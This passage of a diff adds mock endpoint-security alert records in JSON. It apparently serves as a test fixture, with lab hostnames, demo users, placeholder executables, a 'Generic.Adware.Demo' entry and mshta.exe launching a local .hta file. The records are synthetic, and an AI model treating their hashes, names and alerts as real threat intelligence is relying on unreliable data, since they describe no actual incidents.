+        "processUser": "LAB\\demo.user19",
+        "publisherName": "",
+        "isValidCertificate": true,
+        "storyline": "SL-000132",
+        "mitigationStatus": "not_mitigated",
+        "incidentStatus": "unresolved",
+        "analystVerdict": "undefined"
+      },
+      "severity": "High",
+      "agentRealtimeInfo": {
+        "agentComputerName": "LAB-WS-115",
+        "agentOsName": "Windows 11 Enterprise"
+      },
+      "agentDetectionInfo": {
+        "agentIpV4": "198.51.100.132",
+        "agentIpV6": ""
+      },
+      "processes": [
+        {
+          "name": "tool_0.exe",
+          "path": "C:\\Users\\Public\\tool_0.exe",
+          "pid": 1032,
+          "commandLine": "tool_0.exe --run",
+          "startTime": "2026-11-05T17:44:00.000Z",
+          "signed": true
+        }
+      ],
+      "mitigationStatus": []
+    },
+    {
+      "id": "1900000000000000133",
+      "threatInfo": {
+        "threatId": "1900000000000000133",
+        "threatName": "Exécutable non signé en zone utilisateur",
+        "classification": "Suspicious Activity",
+        "confidenceLevel": "suspicious",
+        "identifiedAt": "2026-11-06T07:51:00.000Z",
+        "sha1": "d75472c0be56be61ff83f86d27ef01c50fea75a9",
+        "sha256": "d75472c0be56be61ff83f86d27ef01c50fea75a96c85b44fc2e959786abe1649",
+        "filePath": "C:\\Users\\Public\\tool_1.exe",
+        "originatorProcess": "tool_1.exe",
+        "processUser": "LAB\\demo.user20",
+        "publisherName": "",
+        "isValidCertificate": false,
+        "storyline": "SL-000133",
+        "mitigationStatus": "mitigated",
+        "incidentStatus": "unresolved",
+        "analystVerdict": "undefined"
+      },
+      "severity": "Medium",
+      "agentRealtimeInfo": {
+        "agentComputerName": "LAB-WS-116",
+        "agentOsName": "Windows 11 Enterprise"
+      },
+      "agentDetectionInfo": {
+        "agentIpV4": "198.51.100.133",
+        "agentIpV6": ""
+      },
+      "processes": [
+        {
+          "name": "tool_1.exe",
+          "path": "C:\\Users\\Public\\tool_1.exe",
+          "pid": 1033,
+          "commandLine": "tool_1.exe --run",
+          "startTime": "2026-11-06T07:51:00.000Z",
+          "signed": false
+        }
+      ],
+      "mitigationStatus": [
+        {
+          "action": "quarantine",
+          "status": "success",
+          "mitigationStartedAt": "2026-11-06T08:00:00.000Z"
+        }
+      ]
+    },
+    {
+      "id": "1900000000000000134",
+      "threatInfo": {
+        "threatId": "1900000000000000134",
+        "threatName": "Generic.Adware.Demo",
+        "classification": "PUA",
+        "confidenceLevel": "suspicious",
+        "identifiedAt": "2026-11-07T08:58:00.000Z",
+        "sha1": "bee25d0105a9f43bbb1ee4b169bdfd1e49566ae5",
+        "sha256": "bee25d0105a9f43bbb1ee4b169bdfd1e49566ae5312a7f3343b967ac7148b4bd",
+        "filePath": "C:\\Users\\Public\\tool_2.exe",
+        "originatorProcess": "tool_2.exe",
+        "processUser": "LAB\\demo.user21",
+        "publisherName": "",
+        "isValidCertificate": true,
+        "storyline": "SL-000134",
+        "mitigationStatus": "not_mitigated",
+        "incidentStatus": "unresolved",
+        "analystVerdict": "undefined"
+      },
+      "severity": "Low",
+      "agentRealtimeInfo": {
+        "agentComputerName": "LAB-WS-100",
+        "agentOsName": "Windows 11 Enterprise"
+      },
+      "agentDetectionInfo": {
+        "agentIpV4": "198.51.100.134",
+        "agentIpV6": ""
+      },
+      "processes": [
+        {
+          "name": "tool_2.exe",
+          "path": "C:\\Users\\Public\\tool_2.exe",
+          "pid": 1034,
+          "commandLine": "tool_2.exe --run",
+          "startTime": "2026-11-07T08:58:00.000Z",
+          "signed": true
+        }
+      ],
+      "mitigationStatus": []
+    },
+    {
+      "id": "1900000000000000135",
+      "threatInfo": {
+        "threatId": "1900000000000000135",
+        "threatName": "Comportement inhabituel de mshta",
+        "classification": "Suspicious Activity",
+        "confidenceLevel": "suspicious",
+        "identifiedAt": "2026-11-08T09:05:00.000Z",
+        "sha1": "38aa503817763b4d0c239118b817c50cf94471bd",
+        "sha256": "38aa503817763b4d0c239118b817c50cf94471bd9b107f6829495291f5d0ce0f",
+        "filePath": "C:\\Windows\\System32\\mshta.exe",
+        "originatorProcess": "mshta.exe",
+        "processUser": "LAB\\demo.user22",
+        "publisherName": "Microsoft Windows",
+        "isValidCertificate": true,
+        "storyline": "SL-000135",
+        "mitigationStatus": "not_mitigated",
+        "incidentStatus": "unresolved",
+        "analystVerdict": "undefined"
+      },
+      "severity": "Medium",
+      "agentRealtimeInfo": {
+        "agentComputerName": "LAB-WS-101",
+        "agentOsName": "Windows 11 Enterprise"
+      },
+      "agentDetectionInfo": {
+        "agentIpV4": "198.51.100.135",
+        "agentIpV6": ""
+      },
+      "processes": [
+        {
+          "name": "mshta.exe",
+          "path": "C:\\Windows\\System32\\mshta.exe",
+          "pid": 1035,
+          "commandLine": "mshta.exe C:\\Users\\Public\\notice.hta",
+          "startTime": "2026-11-08T09:05:00.000Z",
+          "signed": true
+        }
+      ],
+      "mitigationStatus": []
+    },
+    {
+      "id": "1900000000000000136",
+      "threatInfo": {
+        "threatId": "1900000000000000136",
+        "threatName": "Generic.Suspicious.Script",
+        "classification": "Suspicious Activity",
+        "confidenceLevel": "suspicious",
+        "identifiedAt": "2026-11-09T10:12:00.000Z",
+        "sha1": "77cf9a9f69bb6c94c4f90892041760fb93aa151e",
+        "sha256": "77cf9a9f69bb6c94c4f90892041760fb93aa151e73cf190bcd7f2d790cfcd323",
+        "filePath": "C:\\Users\\Public\\tool_0.exe",
+        "originatorProcess": "tool_0.exe",
+        "processUser": "LAB\\demo.user23",
+        "publisherName": "",
+        "isValidCertificate": true,
+        "storyline": "SL-000136",
+        "mitigationStatus": "mitigated",
+        "incidentStatus": "unresolved",
+        "analystVerdict": "undefined"
+      },
+      "severity": "High",
+      "agentRealtimeInfo": {
+        "agentComputerName": "LAB-WS-102",
+        "agentOsName": "Windows 11 Enterprise"
+      },
+      "agentDetectionInfo": {
+        "agentIpV4": "198.51.100.136",
+        "agentIpV6": ""
+      },
+      "processes": [
+        {
+          "name": "tool_0.exe",
+          "path": "C:\\Users\\Public\\tool_0.exe",
+          "pid": 1036,
+          "commandLine": "tool_0.exe --run",
+          "startTime": "2026-11-09T10:12:00.000Z",
+          "signed": true
+        }
+      ],
+      "mitigationStatus": [
+        {
+          "action": "quarantine",
+          "status": "success",
+          "mitigationStartedAt": "2026-11-09T11:00:00.000Z"
+        }
+      ]
+    },
+    {
+      "id": "1900000000000000137",
+      "threatInfo": {
+        "threatId": "1900000000000000137",
+        "threatName": "Exécutable non signé en zone utilisateur",
+        "classification": "Suspicious Activity",
+        "confidenceLevel": "suspicious",
+        "identifiedAt": "2026-11-10T11:19:00.000Z",
+        "sha1": "d75472c0be56be61ff83f86d27ef01c50fea75a9",
+        "sha256": "d75472c0be56be61ff83f86d27ef01c50fea75a96c85b44fc2e959786abe1649",
+        "filePath": "C:\\Users\\Public\\tool_1.exe",
+        "originatorProcess": "tool_1.exe",
+        "processUser": "LAB\\demo.user24",
+        "publisherName": "",
+        "isValidCertificate": false,
+        "storyline": "SL-000137",
+        "mitigationStatus": "not_mitigated",
+        "incidentStatus": "unresolved",
+        "analystVerdict": "undefined"
+      },
+      "severity": "Medium",
+      "agentRealtimeInfo": {
+        "agentComputerName": "LAB-WS-103",
+        "agentOsName": "Windows 11 Enterprise"
+      },
+      "agentDetectionInfo": {
+        "agentIpV4": "198.51.100.137",
+        "agentIpV6": ""
+      },
+      "processes": [
+        {
+          "name": "tool_1.exe",
+          "path": "C:\\Users\\Public\\tool_1.exe",
+          "pid": 1037,
+          "commandLine": "tool_1.exe --run",
+          "startTime": "2026-11-10T11:19:00.000Z",
+          "signed": false
+        }
+      ],
+      "mitigationStatus": []
+    },
+    {
+      "id": "1900000000000000138",
+      "threatInfo": {
+        "threatId": "1900000000000000138",
+        "threatName": "Generic.Adware.Demo",
+        "classification": "PUA",
+        "confidenceLevel": "suspicious",
+        "identifiedAt": "2026-11-11T12:26:00.000Z",
+        "sha1": "bee25d0105a9f43bbb1ee4b169bdfd1e49566ae5",
+        "sha256": "bee25d0105a9f43bbb1ee4b169bdfd1e49566ae5312a7f3343b967ac7148b4bd",
+        "filePath": "C:\\Users\\Public\\tool_2.exe",
+        "originatorProcess": "tool_2.exe",
+        "processUser": "LAB\\demo.user25",
+        "publisherName": "",
+        "isValidCertificate": true,
+        "storyline": "SL-000138",
+        "mitigationStatus": "not_mitigated",
+        "incidentStatus": "unresolved",
+        "analystVerdict": "undefined"
+      },
+      "severity": "Low",
+      "agentRealtimeInfo": {
+        "agentComputerName": "LAB-WS-104",
+        "agentOsName": "Windows 11 Enterprise"
+      },
+      "agentDetectionInfo": {
+        "agentIpV4": "198.51.100.138",
+        "agentIpV6": ""
+      },
+      "processes": [
+        {
+          "name": "tool_2.exe",
+          "path": "C:\\Users\\Public\\tool_2.exe",
+          "pid": 1038,
+          "commandLine": "tool_2.exe --run",
+          "startTime": "2026-11-11T12:26:00.000Z",
+          "signed": true
+        }
+      ],
+      "mitigationStatus": []
+    },
+    {
+      "id": "1900000000000000139",
+      "threatInfo": {
+        "threatId": "1900000000000000139",
+        "threatName": "Comportement inhabituel de mshta",
+        "classification": "Suspicious Activity",
+        "confidenceLevel": "suspicious",
+        "identifiedAt": "2026-11-12T13:33:00.000Z",
+        "sha1": "38aa503817763b4d0c239118b817c50cf94471bd",
+        "sha256": "38aa503817763b4d0c239118b817c50cf94471bd9b107f6829495291f5d0ce0f",
+        "filePath": "C:\\Windows\\System32\\mshta.exe",
+        "originatorProcess": "mshta.exe",
+        "processUser": "LAB\\demo.user26",
+        "publisherName": "Microsoft Windows",
+        "isValidCertificate": true,
+        "storyline": "SL-000139",
+        "mitigationStatus": "mitigated",
+        "incidentStatus": "unresolved",
+        "analystVerdict": "undefined"
+      },
+      "severity": "Medium",
+      "agentRealtimeInfo": {
+        "agentComputerName": "LAB-WS-105",
+        "agentOsName": "Windows 11 Enterprise"
+      },
+      "agentDetectionInfo": {
+        "agentIpV4": "198.51.100.139",
+        "agentIpV6": ""
+      },
+      "processes": [
+        {
+          "name": "mshta.exe",
+          "path": "C:\\Windows\\System32\\mshta.exe",
+          "pid": 1039,
+          "commandLine": "mshta.exe C:\\Users\\Public\\notice.hta",
+          "startTime": "2026-11-12T13:33:00.000Z",
+          "signed": true
+        }
+      ],
+      "mitigationStatus": [
+        {
+          "action": "quarantine",
+          "status": "success",
+          "mitigationStartedAt": "2026-11-12T14:00:00.000Z"
+        }
+      ]
+    }
+  ]
+}
